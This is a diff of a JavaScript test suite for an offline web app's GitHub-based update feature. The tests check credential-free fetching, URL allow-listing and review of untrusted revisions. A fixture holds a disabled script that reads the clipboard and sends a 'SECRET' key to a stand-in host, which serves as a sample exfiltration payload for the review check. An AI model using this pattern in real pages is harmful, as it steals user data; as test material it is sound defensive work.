@@ -13,7 +13,7 @@ const wait=()=>new Promise(r=>setImmediate(r));
 const plain='<title>Loop Notes</title><p>Offline demo</p><script>window.sentinel=true;</script>';
 const revision=plain+'<script>if(false){navigator.clipboard.readText();fetch("https://sample.invalid/private?key=SECRET");}</script>';
 class Control {
-  constructor(tag){this.dataset={};this.tag=tag;this.value='';this.children=[];this.style={setProperty(){}};this.classList={toggle(){}};this.attributes={};}
+  constructor(tag){this.dataset={};this.tag=tag;this.value='';this.children=[];this.style={setProperty(){}};this.classList={toggle(){},add(){}};this.attributes={};this.isConnected=true;}
   append(...kids){this.children.push(...kids);}
   replaceChildren(...kids){this.children=kids;}
   get firstChild(){return this.children[0];}
@@ -56,7 +56,7 @@ async function screen({noCrypto=false,store=new Map(),html=dist}={}) {
     const c=new Control(tag); if(tag==='input')inputs.push(c);return c;
    }};
  const deny=()=>{network.push('request');throw Error('network unavailable');};
- const env=vm.createContext({URL,document,Blob,TextEncoder,TextDecoder,atob,btoa,structuredClone,DecompressionStream,
+ const env=vm.createContext({URL,document,Blob,File,Response,AbortController,TextEncoder,TextDecoder,atob,btoa,structuredClone,DecompressionStream,
   crypto:noCrypto?{getRandomValues:crypto.getRandomValues.bind(crypto)}:crypto,
   setTimeout:()=>0,clearTimeout(){},setInterval(){},queueMicrotask,
   addEventListener(){},indexedDB:storage(store),localStorage:{getItem(){return null;},removeItem(){},setItem(){}},
@@ -114,6 +114,92 @@ test('emitted app stages, cancels, trusts, compares, rolls back and preserves sa
  assert.equal(x.store.get(key).value.draft,'keep');
  await x.dock('Loop Notes');assert.equal(x.launched.length,1);assert.equal(x.launched[0].html,plain);
  assert.deepEqual(x.network,[]);
+});
+const publicFile='https://github.com/jujubeans85/test-app/blob/main/Loop.html';
+function gitInput(x,value){
+ const field=x.panel.findAll(k=>k.tag==='input'&&(k.attributes['aria-label']||k.ariaLabel)==='Public GitHub file')[0];
+ assert.ok(field,'Missing public GitHub file field');
+ field.value=value;field.oninput?.({target:field});
+}
+test('Folio Update keeps the active import intact and offers a reviewed local replacement path',async()=>{
+ const x=await screen();
+ await x.drop(file(plain));await x.click('Trust & add to dock');await x.dock('Loop Notes');
+ const installed=structuredClone(x.cfg());
+ await x.el('appUpdate').click();
+ assert.equal(x.title(),'Update JUICE OS');
+ const links=x.panel.findAll(k=>k.tag==='a');
+ assert.equal(links.length,1);
+ assert.equal(links[0].href,'https://jujubeans85.github.io/juice-os/JUICE-OS-Folio.zip');
+ assert.match(x.panel.textContent,/Install update/);
+ gitInput(x,publicFile);
+ const check=x.button('Check GitHub file');
+ await check.click();
+ assert.ok(check.disabled||/offline|reconnect/i.test(x.el('toast').textContent+' '+x.panel.textContent));
+ await x.click('Return to app');
+ assert.equal(x.el('work').hidden,false);
+ assert.equal(x.launched.length,1);assert.deepEqual(x.cfg(),installed);
+ assert.deepEqual(x.network,[]);
+});
+test('a public GitHub file is fetched without credentials and passes through the existing update review',async()=>{
+ const x=await screen();
+ await x.drop(file(plain));await x.click('Trust & add to dock');
+ const installed=structuredClone(x.cfg()),original=installed.custom[0],key='state.'+original.id;
+ x.store.set(key,{rev:1,value:{draft:'private draft'}});
+ await x.dock('Loop Notes');
+ const calls=[];
+ x.env.navigator.onLine=true;
+ x.env.fetch=async (url,options)=>{
+  calls.push([String(url),options]);
+  return new Response(revision,{headers:{'Content-Type':'text/plain; charset=utf-8'}});
+ };
+ await x.el('appUpdate').click();
+ for(const invalid of [publicFile.replace('github.com','github.com.invalid'),publicFile.replace('https:','http:'),
+    publicFile.replace('jujubeans85','another-owner'),publicFile.replace('/main/','/other/'),
+    publicFile.replace('github.com','demo:password@github.com'),publicFile+'?token=example']){
+  gitInput(x,invalid);await x.click('Check GitHub file');
+  assert.equal(calls.length,0,'Rejected addresses must never leave the device');
+ }
+ gitInput(x,publicFile);
+ assert.equal(calls.length,0);
+ await x.click('Check GitHub file');
+ assert.equal(calls.length,1);
+ const [[url,options]]=calls;
+ assert.equal(url,'https://raw.githubusercontent.com/jujubeans85/test-app/main/Loop.html');
+ assert.equal(options.credentials,'omit');assert.equal(options.referrerPolicy,'no-referrer');
+ assert.equal(options.redirect,'error');assert.equal(options.method||'GET','GET');
+ assert.equal(options.body,undefined);
+ assert.equal(new Headers(options.headers).has('Authorization'),false);
+ assert.equal(x.title(),'Review update',x.el('toast').textContent);
+ assert.match(x.panel.textContent,/Compared with trusted v1/);
+ assert.match(x.panel.textContent,/Reads clipboard/);assert.doesNotMatch(x.panel.textContent,/SECRET/);
+ assert.ok(x.button('Trust & update').disabled);
+ assert.deepEqual(x.cfg(),installed);assert.equal(x.store.get(original.file),plain);
+ assert.equal(x.launched.length,1);assert.equal(x.launched[0].html,plain);
+ assert.equal(x.el('work').hidden,false);
+ x.ack();await x.click('Trust & update');
+ assert.equal(x.title(),'Install updates?');assert.deepEqual(x.cfg(),installed);
+ await x.click('Install updates');
+ const current=x.cfg().custom[0];
+ assert.equal(current.version,2);assert.equal(current.guard.hash,hash(revision));
+ assert.equal(current.previous.file,original.file);assert.equal(x.store.get(key).value.draft,'private draft');
+ assert.equal(x.launched.length,1);assert.equal(x.env.sentinel,undefined);
+ assert.equal(calls.length,1);assert.deepEqual(x.network,[]);
+});
+test('closing the update panel discards a late GitHub response',async()=>{
+ const x=await screen();
+ await x.drop(file(plain));await x.click('Trust & add to dock');await x.dock('Loop Notes');
+ const before=structuredClone(x.cfg());
+ x.env.navigator.onLine=true;
+ let resolve;
+ x.env.fetch=()=>new Promise(ok=>{resolve=ok});
+ await x.el('appUpdate').click();
+ gitInput(x,publicFile);
+ const pending=x.click('Check GitHub file');
+ assert.equal(x.button('Check GitHub file').disabled,true);
+ await x.click('Return to app');
+ resolve(new Response(revision));await pending;
+ assert.equal(x.el('modal').open,false);assert.deepEqual(x.cfg(),before);
+ assert.equal(x.launched.length,1);assert.equal(x.el('work').hidden,false);
 });
 test('matching names and batches start on Skip, and duplicates do not bypass the report',async()=>{
  const x=await screen();await x.drop(file(plain));await x.click('Trust & add to dock');
